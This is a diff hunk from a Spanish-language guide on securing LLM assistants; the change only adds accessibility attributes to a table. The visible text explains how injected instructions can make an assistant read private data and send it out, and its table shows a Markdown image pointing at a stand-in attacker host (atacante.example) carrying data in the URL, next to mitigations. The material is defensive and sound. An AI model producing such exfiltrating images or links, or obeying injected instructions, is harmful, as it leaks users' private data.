@@ -8,7 +8,7 @@
 <p>Con las tres presentes, un atacante puede escribir en el canal 2 una instrucción que ordene leer del canal 1 y enviar por el canal 3. <strong>La regla de diseño es quitar al menos una de las tres en cada flujo</strong>, no "filtrar mejor". Es un análisis que se hace por flujo de datos, no por sistema: el mismo asistente puede tener un flujo seguro (resumir un documento interno sin salida externa) y otro explotable (leer correos entrantes con capacidad de responder).</p>
 <h3 id="s2151">21.5.1 Los canales de salida que nadie apunta en el diagrama</h3>
 <table>
-<thead><tr><th>Canal</th><th>Cómo se exfiltra</th><th>Mitigación</th></tr></thead>
+<thead><tr><th scope="col">Canal</th><th scope="col">Cómo se exfiltra</th><th scope="col">Mitigación</th></tr></thead>
 <tbody>
 <tr><td><strong>Imágenes Markdown</strong></td><td>El modelo genera <code>![](https://atacante.example/p?d=DATOS)</code>. El cliente de chat carga la imagen automáticamente y la petición HTTP entrega los datos, sin que el usuario haga clic. Es la técnica de exfiltración más documentada contra asistentes comerciales desde 2023.</td><td>No renderizar imágenes de dominios no permitidos; Content-Security-Policy estricta; reescribir o eliminar URLs en la salida (Capa 3 del sándwich).</td></tr>
 <tr><td><strong>Enlaces</strong></td><td>Igual, pero requiere un clic. El texto del enlace puede ser engañoso ("Ver detalle de tu reclamación").</td><td>Mostrar el dominio real; lista de dominios permitidos; no generar enlaces con parámetros construidos por el modelo.</td></tr>
